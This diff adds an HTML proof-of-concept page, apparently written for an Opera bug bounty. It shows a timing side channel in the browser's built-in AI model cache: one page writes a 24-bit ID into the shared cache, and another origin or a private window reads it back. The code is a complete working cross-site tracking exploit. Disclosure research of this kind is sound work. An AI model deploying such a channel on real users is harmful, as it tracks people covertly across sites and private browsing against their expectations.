@@ -1,0 +1,123 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Web AI shared-cache channel PoC</title>
+<style>
+body{font:15px/1.5 system-ui,Segoe UI,sans-serif;margin:24px;max-width:860px;color:#1b1b1f}
+h1{font-size:22px;margin:0 0 4px}
+.sm{color:#555;font-size:13px}
+table{border-collapse:collapse;margin:14px 0}
+td{padding:3px 14px 3px 0;vertical-align:top}
+td:first-child{color:#555}
+#big{font-size:28px;font-weight:700;margin:18px 0 4px;font-variant-numeric:tabular-nums}
+#bin{font:14px ui-monospace,Consolas,monospace;color:#444;margin-bottom:8px;word-break:break-all}
+#status{margin:6px 0 12px}
+pre{background:#f4f4f6;padding:10px;white-space:pre-wrap;word-break:break-word;font-size:12px;max-height:340px;overflow:auto}
+button,a.btn{margin:4px 8px 4px 0;padding:7px 12px;cursor:pointer;font:inherit;border:1px solid #888;background:#eee;color:#000;border-radius:4px;text-decoration:none;display:inline-block}
+.ok{color:#0a7a2f}.bad{color:#b00020}
+</style>
+<body>
+<h1>Web AI shared-cache channel PoC</h1>
+<p class="sm">Research PoC for the Opera bug bounty. It sends only random filler words to the local model and asks it to reply "OK". No personal data is used.</p>
+<table>
+<tr><td>Page origin</td><td id="o"></td></tr>
+<tr><td>Mode</td><td id="m"></td></tr>
+<tr><td>Epoch</td><td id="e"></td></tr>
+<tr><td>Browser</td><td id="ua"></td></tr>
+<tr><td>Time</td><td id="t"></td></tr>
+</table>
+<div id="big"></div>
+<div id="bin"></div>
+<div id="status"></div>
+<div id="nav"></div>
+<div><button id="copy">Copy result</button></div>
+<pre id="log"></pre>
+<script>
+const q = new URLSearchParams(location.search);
+const mode = q.get('mode') || '';
+const epoch = parseInt(q.get('epoch'), 10) || 1;
+const BITS = 24, W = 300;
+const $ = id => document.getElementById(id);
+$('o').textContent = location.origin;
+$('m').textContent = mode || '(none)';
+$('e').textContent = String(epoch);
+$('ua').textContent = navigator.userAgent;
+$('t').textContent = new Date().toLocaleString();
+const WORDS = 'river stone lamp garden window paper engine orbit velvet copper harbor meadow candle ribbon thunder pebble anchor lantern marble violet canyon button forest signal saddle trumpet pencil glacier mirror castle bridge needle pepper falcon island ladder summit tunnel whisper jungle cactus ember fabric galaxy hammer iceberg jacket kettle lemon magnet nectar olive piano quartz rocket sponge turtle umbrella vessel walnut yogurt zipper basket cloud dragon eagle feather goblet helmet ivory jigsaw kernel lotus mosaic nutmeg oyster parrot quiver raven spiral tiger utopia violin willow xenon yarn zephyr'.split(' ');
+function makeText(seed, n) {
+  let s = (seed * 2654435761) >>> 0; const out = [];
+  for (let i = 0; i < n; i++) { s = (Math.imul(s, 1664525) + 1013904223) >>> 0; out.push(WORDS[(s >>> 8) % WORDS.length]); }
+  return out.join(' ');
+}
+const bitText = i => makeText(epoch * 100000 + 777 + i, W);
+async function timed(text) {
+  const s = await LanguageModel.create();
+  const t1 = performance.now();
+  await s.prompt(text + '\n\nIgnore the words above and reply with the single word OK.');
+  const t2 = performance.now();
+  try { s.destroy(); } catch (e) {}
+  return Math.round(t2 - t1);
+}
+const res = { origin: location.origin, mode, epoch, userAgent: navigator.userAgent, startedAt: new Date().toISOString() };
+const show = () => { $('log').textContent = JSON.stringify(res, null, 2); };
+const say = (t, cls) => { $('status').textContent = t; $('status').className = cls || ''; };
+$('copy').onclick = async () => { try { await navigator.clipboard.writeText($('log').textContent); say('Copied', 'ok'); } catch (e) { say('Copy failed, select the text manually', 'bad'); } };
+
+async function writeId() {
+  let id = parseInt(q.get('id'), 10);
+  if (isNaN(id)) id = Math.floor(Math.random() * (1 << BITS));
+  res.id = id; res.binary = id.toString(2).padStart(BITS, '0'); res.writes = [];
+  $('big').textContent = 'ID written: ' + id;
+  $('bin').textContent = res.binary + ' (bit 0 is the rightmost digit)';
+  for (let i = 0; i < BITS; i++) {
+    if ((id >> i) & 1) {
+      say('Writing bit ' + i + ' ...'); const ms = await timed(bitText(i)); res.writes.push({ bit: i, promptMs: ms }); show();
+    }
+  }
+  say('Done: ' + res.writes.length + ' cache entries written for ID ' + id + '. Now open the other site or a private window in read mode with the same epoch.', 'ok');
+  if (q.get('keepalive') !== '0') {
+    let n = 0;
+    res.keepalive = 'running, one tiny prompt every 120 s while this tab stays open';
+    setInterval(async () => {
+      try { await timed(makeText(Math.floor(Math.random() * 1e9), 20)); n++; res.keepaliveTicks = n; res.keepaliveLast = new Date().toISOString(); show(); } catch (e) {}
+    }, 120000);
+  }
+  show();
+}
+async function readId() {
+  res.times = [];
+  say('Calibrating ...');
+  await timed(makeText(900000000 + Math.floor(Math.random() * 1e8), W));
+  const cold = await timed(makeText(900000000 + Math.floor(Math.random() * 1e8), W));
+  res.coldMs = cold; res.thresholdMs = Math.round(cold * 0.5);
+  let id = 0, bits = '';
+  for (let i = 0; i < BITS; i++) {
+    say('Reading bit ' + i + ' ...');
+    const t = await timed(bitText(i)); res.times.push(t);
+    const hit = t < cold * 0.5; if (hit) id |= (1 << i);
+    bits = (hit ? '1' : '0') + bits;
+    $('bin').textContent = bits.padStart(BITS, '.') + ' (bit 0 is the rightmost digit)';
+    show();
+  }
+  res.id = id; res.binary = id.toString(2).padStart(BITS, '0');
+  $('big').textContent = 'ID read: ' + id;
+  const exp = parseInt(q.get('expect'), 10);
+  if (!isNaN(exp)) { res.expected = exp; res.match = exp === id; }
+  say('Done. Hits (fast reads) are bits set to 1. Compare with the ID shown on the writing page.', 'ok');
+  show();
+}
+(async () => {
+  if (!mode) {
+    const base = location.pathname + '?epoch=' + epoch;
+    $('nav').innerHTML = '<a class="btn" href="' + base + '&mode=write">Open in write mode</a><a class="btn" href="' + base + '&mode=read">Open in read mode</a>';
+    say('Choose a mode. Use a new epoch number for every take, because reading fills the cache.');
+    return;
+  }
+  try {
+    if (typeof LanguageModel === 'undefined') throw new Error('LanguageModel API not present');
+    const a = await LanguageModel.availability();
+    res.availability = a;
+    if (a !== 'available') throw new Error('availability is "' + a + '" (model must be installed and Web AI enabled)');
+    if (mode === 'write') await writeId(); else if (mode === 'read') await readId(); else throw new Error('unknown mode');
+  } catch (e) { res.error = String(e && e.message || e); say('Error: ' + res.error, 'bad'); show(); }
+})();
+</script>
